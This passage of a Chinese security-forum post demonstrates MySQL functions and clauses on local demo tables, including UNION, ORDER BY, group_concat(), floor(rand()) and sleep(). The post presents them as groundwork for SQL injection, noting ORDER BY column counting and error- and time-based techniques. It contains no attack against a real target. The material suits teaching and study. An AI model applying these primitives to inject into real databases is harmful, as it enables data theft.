+<tr>
+<td>220</td>
+<td>xx</td>
+<td>99</td>
+</tr>
+</tbody>
+</table>
+</div><p>数据库<code>demo</code>,表<code>b</code></p>
+<div class="">
+<table>
+<thead>
+<tr>
+<th>number</th>
+<th>name</th>
+<th>grades</th>
+<th>id</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>2018</td>
+<td>we</td>
+<td>100</td>
+<td>3</td>
+</tr>
+<tr>
+<td>2019</td>
+<td>qw</td>
+<td>67</td>
+<td>4</td>
+</tr>
+<tr>
+<td>2020</td>
+<td>qa</td>
+<td>68</td>
+<td>8</td>
+</tr>
+<tr>
+<td>2021</td>
+<td>fg</td>
+<td>36</td>
+<td>2</td>
+</tr>
+<tr>
+<td>2022</td>
+<td>df</td>
+<td>23</td>
+<td>1</td>
+</tr>
+<tr>
+<td>2023</td>
+<td>bv</td>
+<td>12</td>
+<td>9</td>
+</tr>
+</tbody>
+</table>
+</div><h2>union</h2>
+<blockquote>
+<p>UNION 操作符用于合并两个或多个 SELECT 语句的结果集。请注意，UNION 内部的每个 SELECT 语句必须拥有相同数量的列。列也必须拥有相似的数据类型。同时，每个 SELECT 语句中的列的顺序必须相同。</p>
+</blockquote>
+<pre><code>mysql&gt; select name,grades from a union select name,1 from b;
++------+--------+
+| name | grades |
++------+--------+
+| xh   |     98 |
+| xa   |     99 |
+| xd   |     60 |
+| xf   |     58 |
+| as   |    100 |
+| xx   |     99 |
+| we   |      1 |
+| qw   |      1 |
+| qa   |      1 |
+| fg   |      1 |
+| df   |      1 |
+| bv   |      1 |
++------+--------+
+12 rows in set (0.00 sec)
+</code></pre>
+<h2>order by</h2>
+<blockquote>
+<p>ORDER BY 语句用于根据指定的列对结果集进行排序。默认按照升序对记录进行排序。</p>
+</blockquote>
+<pre><code>mysql&gt; select grades from a order by grades;
++--------+
+| grades |
++--------+
+|     58 |
+|     60 |
+|     98 |
+|     99 |
+|     99 |
+|    100 |
++--------+
+6 rows in set (0.00 sec)
+
+
+#这里很清楚的可以看到如何使用order by来判断列数
+mysql&gt; select * from a where grades=60;
++-----+------+--------+
+| id  | name | grades |
++-----+------+--------+
+| 203 | xd   |     60 |
++-----+------+--------+
+1 row in set (0.00 sec)
+
+mysql&gt; select * from a where grades=60 order by 3;
++-----+------+--------+
+| id  | name | grades |
++-----+------+--------+
+| 203 | xd   |     60 |
++-----+------+--------+
+1 row in set (0.00 sec)
+
+mysql&gt; select * from a where grades=60 order by 4;
+ERROR 1054 (42S22): Unknown column '4' in 'order clause'
+</code></pre>
+<h2>group by</h2>
+<blockquote>
+<p>GROUP BY 语句用于结合合计函数，根据一个或多个列对结果集进行分组。在分组的列上我们可以使用 COUNT, SUM, AVG,等函数。</p>
+</blockquote>
+<pre><code>接下来我们使用 GROUP BY 语句 将数据表按成绩进行分组，并统计每个成绩有多少条记录：
+mysql&gt; select grades,count(*) from a group by grades ;
++--------+----------+
+| grades | count(*) |
++--------+----------+
+|     58 |        1 |
+|     60 |        1 |
+|     98 |        1 |
+|     99 |        2 |
+|    100 |        1 |
++--------+----------+
+5 rows in set (0.00 sec)
+</code></pre>
+<h2>count()</h2>
+<blockquote>
+<p>count()函数返回指定列的值的数目（NULL 不计入）：</p>
+</blockquote>
+<pre><code>mysql&gt; select count(name) from a;
++-------------+
+| count(name) |
++-------------+
+|           6 |
++-------------+
+1 row in set (0.00 sec)
+</code></pre>
+<h2>concat()</h2>
+<blockquote>
+<p>concat()函数用于连接两个字符串，形成一个字符串。</p>
+</blockquote>
+<pre><code>mysql&gt; select concat('hello','-','MySQL');
++-----------------------------+
+| concat('hello','-','MySQL') |
++-----------------------------+
+| hello-MySQL                 |
++-----------------------------+
+1 row in set (0.00 sec)
+
+mysql&gt; select concat(name,'-',grades) from a;
++-------------------------+
+| concat(name,'-',grades) |
++-------------------------+
+| xh-98                   |
+| xa-99                   |
+| xd-60                   |
+| xf-58                   |
+| as-100                  |
+| xx-99                   |
++-------------------------+
+6 rows in set (0.00 sec)
+</code></pre>
+<h2>concat_ws()</h2>
+<blockquote>
+<p>同concat()一样，不过可以指定分割符号；</p>
+</blockquote>
+<pre><code>mysql&gt; select concat_ws('-',name,grades) from a;
++----------------------------+
+| concat_ws('-',name,grades) |
++----------------------------+
+| xh-98                      |
+| xa-99                      |
+| xd-60                      |
+| xf-58                      |
+| as-100                     |
+| xx-99                      |
++----------------------------+
+6 rows in set (0.00 sec)
+
+mysql&gt; select concat_ws('~',name,grades) from a;
++----------------------------+
+| concat_ws('~',name,grades) |
++----------------------------+
+| xh~98                      |
+| xa~99                      |
+| xd~60                      |
+| xf~58                      |
+| as~100                     |
+| xx~99                      |
++----------------------------+
+6 rows in set (0.00 sec)
+</code></pre>
+<h2>group_concat()</h2>
+<blockquote>
+<p>group_concat()函数返回一个字符串结果，该结果由分组中的值连接组合而成。</p>
+</blockquote>
+<pre><code>mysql&gt; select group_concat(name) from a;
++--------------------+
+| group_concat(name) |
++--------------------+
+| xh,xa,xd,xf,as,xx  |
++--------------------+
+1 row in set (0.00 sec)
+
+mysql&gt; select group_concat(name,'-',grades) from a;
++--------------------------------------+
+| group_concat(name,'-',grades)        |
++--------------------------------------+
+| xh-98,xa-99,xd-60,xf-58,as-100,xx-99 |
++--------------------------------------+
+1 row in set (0.00 sec)
+</code></pre>
+<h2>floor()</h2>
+<blockquote>
+<p>floor()函数返回小于等于该值的最大整数.</p>
+</blockquote>
+<pre><code>mysql&gt; select floor(1);
++----------+
+| floor(1) |
++----------+
+|        1 |
++----------+
+1 row in set (0.00 sec)
+
+mysql&gt; select floor(1.8);
++------------+
+| floor(1.8) |
++------------+
+|          1 |
++------------+
+1 row in set (0.00 sec)
+
+mysql&gt; select floor(-1.8);
++-------------+
+| floor(-1.8) |
++-------------+
+|          -2 |
++-------------+
+1 row in set (0.00 sec)
+</code></pre>
+<h2>rand()</h2>
+<blockquote>
+<p>rand()函数产生一个在 0 和 1 之间的随机数；当使用整数作为参数调用时，rand()使用该值作为随机数的种子发生器。每次种子使用给定值生成，rand()将产生一个可重复的系列数字。使用floor(rand(0)*2)报错原理探究：<a href="https://www.freebuf.com/column/235496.html" rel="noopener noreferrer nofollow ugc">https://www.freebuf.com/column/235496.html</a></p>
+</blockquote>
+<pre><code>mysql&gt; select rand(),rand(),rand();
++-----------------------+--------------------+--------------------+
+| rand()                | rand()             | rand()             |
++-----------------------+--------------------+--------------------+
+| 0.0038789194113378594 | 0.8006417348986881 | 0.9915719469930715 |
++-----------------------+--------------------+--------------------+
+1 row in set (0.00 sec)
+
+mysql&gt; select rand(1),rand(1),rand(1);
++---------------------+---------------------+---------------------+
+| rand(1)             | rand(1)             | rand(1)             |
++---------------------+---------------------+---------------------+
+| 0.40540353712197724 | 0.40540353712197724 | 0.40540353712197724 |
++---------------------+---------------------+---------------------+
+1 row in set (0.00 sec)
+</code></pre>
+<h2>sleep()</h2>
+<blockquote>
+<p>延长查询数据消耗的时间</p>
+</blockquote>
+<pre><code>mysql&gt; select * from a;
++-----+------+--------+
+| id  | name | grades |
++-----+------+--------+
+| 201 | xh   |     98 |
+| 202 | xa   |     99 |
+| 203 | xd   |     60 |
+| 204 | xf   |     58 |
+| 205 | as   |    100 |
+| 220 | xx   |     99 |
++-----+------+--------+
+6 rows in set (0.00 sec)
+查询6条数据每条数据消耗3秒，6条数据全部查完消耗18秒
+mysql&gt; select *,sleep(3) from a;
++-----+------+--------+----------+
+| id  | name | grades | sleep(3) |
++-----+------+--------+----------+
+| 201 | xh   |     98 |        0 |
+| 202 | xa   |     99 |        0 |
+| 203 | xd   |     60 |        0 |
+| 204 | xf   |     58 |        0 |
+| 205 | as   |    100 |        0 |
+| 220 | xx   |     99 |        0 |
++-----+------+--------+----------+
+6 rows in set (18.00 sec)
+</code></pre>
+<h2>mid()</h2>
+<blockquote>
+<p>mid()函数返回从指定位置开始的子字符串。</p>
+</blockquote>
+<pre><code>mysql&gt; select mid('hello-word',1,4);
++-----------------------+
+| mid('hello-word',1,4) |
++-----------------------+
+| hell                  |
++-----------------------+
+1 row in set (0.01 sec)
+
+mysql&gt; select mid('hello-word',3);
++---------------------+
+| mid('hello-word',3) |
++---------------------+
+| llo-word            |
++---------------------+
+1 row in set (0.00 sec)
+</code></pre>
+<h2>left()，right()</h2>
+<blockquote>
+<p>left()函数返回从左侧开始的字符串</p>
+<p>right()函数返回从右侧开始的字符串</p>
+</blockquote>
+<pre><code>mysql&gt; select left('hello-word',2);
++----------------------+
+| left('hello-word',2) |
++----------------------+
+| he                   |
++----------------------+
+1 row in set (0.00 sec)
+
+mysql&gt; select right('hello-word',2);
++-----------------------+
+| right('hello-word',2) |
++-----------------------+
+| rd                    |
++-----------------------+
+1 row in set (0.00 sec)
+</code></pre></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>2</span></div></article>
+<nav class="prevnext"><a href="../../../archive.html?cat=7">← 返回板块</a><a href="#p1">回到首帖 ↑</a></nav></main>
+<dialog aria-label="查看原图"><img alt=""><a target="_blank" rel="noopener">打开原图 ↗</a><button>关闭</button></dialog><footer class="wrap foot"><a href="../../../index.html">parrotsec-cn.org　·　2017 — 2026</a><a href="../../../all.html">主题总目</a><a href="https://github.com/ParrotSec-CN" rel="noopener noreferrer">GitHub ↗</a></footer></body></html>
